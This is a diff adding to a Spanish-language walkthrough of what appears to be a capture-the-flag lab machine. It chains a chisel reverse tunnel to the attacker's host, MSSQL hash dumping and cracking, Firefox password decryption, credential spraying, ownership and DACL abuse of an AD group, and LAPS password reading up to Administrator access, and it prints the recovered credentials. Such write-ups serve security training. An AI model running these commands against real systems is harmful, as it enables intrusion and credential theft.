@@ -496,6 +496,223 @@ y tenemos acceso a la vm
 ahora vemos a verlos puertos internos del sistema&#x20;
 
 {% code overflow="wrap" %}
-```
+```bash
+chisel server --port 9999 --reverse
 ```
 {% endcode %}
+
+{% code overflow="wrap" %}
+```bash
+.\chisel.exe client http://10.10.15.2:9999 R:11433:127.0.0.1:1433
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2237).png" alt=""><figcaption></figcaption></figure>
+
+y nos conectmaos&#x20;
+
+{% code overflow="wrap" %}
+```bash
+mssqlclient.py db_admin@127.0.0.1 -p 11433
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2243).png" alt=""><figcaption></figcaption></figure>
+
+vamos a enumerar las db y veos que hay una de backup
+
+{% code overflow="wrap" %}
+```bash
+SELECT name FROM sys.databases;
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2245).png" alt=""><figcaption></figcaption></figure>
+
+nos conectamos y enumeraos los usuarios
+
+{% code overflow="wrap" %}
+```bash
+use streamio_backup;
+```
+{% endcode %}
+
+enumeramos las tablas
+
+{% code overflow="wrap" %}
+```bash
+SELECT TABLE_SCHEMA, TABLE_NAME FROM INFORMATION_SCHEMA.TABLES;
+```
+{% endcode %}
+
+y luego enumeramos el contenidod
+
+> nikk37:389d14cb8e4e9b94b137deb1caf0612a\
+> yoshihide:b779ba15cedfd22a023c4d8bcf5f2332\
+> James:c660060492d9edcaa8332d89c99c9239\
+> Theodore:925e5408ecb67aea449373d668b7359e\
+> Samantha:083ffae904143c4796e464dac33c1f7d\
+> Lauren:08344b85b329d7efd611b7a7743e8a09\
+> William:d62be0dc82071bccc1322d64ec5b6c51\
+> Sabrina:f87d3c0d6c8fd686aacc6627f1f493a5
+
+<figure><img src="../../.gitbook/assets/image (2253).png" alt=""><figcaption></figcaption></figure>
+
+crackeamostodo con john&#x20;
+
+{% code overflow="wrap" %}
+```bash
+john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2259).png" alt=""><figcaption></figcaption></figure>
+
+y nos enceuntra el usuario nikk37 con lacontraseña : get\_dem\_girls2@yahoo.com
+
+y en lacaprtea users vemos que exsite
+
+<figure><img src="../../.gitbook/assets/image (2264).png" alt=""><figcaption></figcaption></figure>
+
+las credneciales son correctas y nos conectmaos como el y cosnegumos la flag de users.txt
+
+{% code overflow="wrap" %}
+```bash
+nxc smb 10.129.11.144 -u 'nikk37' -p 'get_dem_girls2@yahoo.com'
+nxc winrm 10.129.11.144 -u 'nikk37' -p 'get_dem_girls2@yahoo.com'
+evil-winrm -i 10.129.11.144 -u 'nikk37' -p 'get_dem_girls2@yahoo.com'
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2266).png" alt=""><figcaption></figcaption></figure>
+
+
+
+lanzamos lean peas
+
+nos detecta esto Firefox stores encrypted passwords in logins.json and the decryption key in key4.db. This tool:
+
+{% code overflow="wrap" %}
+```
+Firefox credentials file exists at C:\Users\nikk37\AppData\Roaming\Mozilla\Firefox\Profiles\br53rxeg.default-release\key4.db
+    Firefox credentials file exists at C:\Users\nikk37\AppData\Roaming\Mozilla\Firefox\Profiles\br53rxeg.default-release\logins.json
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2269).png" alt=""><figcaption></figcaption></figure>
+
+paradecrypr vamos a installar
+
+{% embed url="https://github.com/lclevy/firepwd" %}
+
+y descargmaos todo el dossier y descriptamos&#x20;
+
+{% code overflow="wrap" %}
+```bash
+python3 firepwd.py -d /workspace/exploits/decrypt/Profiles/br53rxeg.default-release/
+```
+{% endcode %}
+
+recuepramos las creds que te conectan a slack.streamio.htb
+
+> admin:JDg0dd1s@d0p3cr3@t0r\
+> nikk37:n1kk1sd0p3t00:)\
+> yoshihide:paddpadd@12\
+> JDgodd:password@12
+
+<figure><img src="../../.gitbook/assets/image (2270).png" alt=""><figcaption></figcaption></figure>
+
+vamos a enumerar con nxc a ver si perftene a alguien esa contra&#x20;
+
+{% code overflow="wrap" %}
+```bash
+nxc smb 10.129.11.144 -u users_dc -p passwords_v2 --continue-on-success
+```
+{% endcode %}
+
+y es de JDgodd
+
+* JDgodd
+* JDg0dd1s@d0p3cr3@t0r
+
+<figure><img src="../../.gitbook/assets/image (2271).png" alt=""><figcaption></figcaption></figure>
+
+vamos a hacer un bloddhound
+
+{% code overflow="wrap" %}
+```bash
+bloodhound-python -u 'JDgodd' -p 'JDg0dd1s@d0p3cr3@t0r' -d streamio.htb -dc streamio.htb -ns 10.129.11.144 -c All --zip
+```
+{% endcode %}
+
+vemos que nuestro usario tiene derecho a write owner el grupo core\_staff
+
+<figure><img src="../../.gitbook/assets/image (2272).png" alt=""><figcaption></figcaption></figure>
+
+{% code overflow="wrap" %}
+```bash
+owneredit.py -action write -new-owner 'JDgodd' -target 'CORE STAFF' 'streamio.htb'/'JDgodd':'JDg0dd1s@d0p3cr3@t0r'
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2279).png" alt=""><figcaption></figcaption></figure>
+
+Modifying the rights
+
+To abuse ownership of a group object, you may grant yourself the AddMember permission.
+
+Impacket's dacledit can be used for that purpose (cf. "grant rights" reference for the link).
+
+{% code overflow="wrap" %}
+```bash
+dacledit.py -action write -principal 'JDgodd' -rights FullControl -target 'CORE STAFF' 'streamio.htb'/'JDgodd':'JDg0dd1s@d0p3cr3@t0r'
+```
+{% endcode %}
+
+y nos añadimos al grupo&#x20;
+
+{% code overflow="wrap" %}
+```bash
+net rpc group addmem "CORE STAFF" "JDgodd" -U "streamio.htb"/"JDgodd"%"JDg0dd1s@d0p3cr3@t0r" -S "10.129.11.144" 
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2285).png" alt=""><figcaption></figcaption></figure>
+
+y vemos ahro a que pertenecemos a este grupo
+
+{% code overflow="wrap" %}
+```bash
+net user JDgodd
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2286).png" alt=""><figcaption></figcaption></figure>
+
+vemos que este grupo puede read laps password
+
+<figure><img src="../../.gitbook/assets/image (2287).png" alt=""><figcaption></figcaption></figure>
+
+pour exploit&#x20;
+
+{% embed url="https://www.thehacker.recipes/ad/movement/dacl/readlapspassword" %}
+
+{% code overflow="wrap" %}
+```bash
+pyLAPS.py --action get -d "streamio.htb" -u "JDgodd" -p "JDg0dd1s@d0p3cr3@t0r" --dc-ip "10.129.11.144"
+```
+{% endcode %}
+
+we recover the administrator password 'NR/v27+3&8h8w\['
+
+<figure><img src="../../.gitbook/assets/image (2288).png" alt=""><figcaption></figcaption></figure>
+
+y nos conecmos&#x20;
+
+{% code overflow="wrap" %}
+```bash
+evil-winrm -i 10.129.11.144 -u Administrator -p 'NR/v27+3&8h8w['
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2289).png" alt=""><figcaption></figcaption></figure>
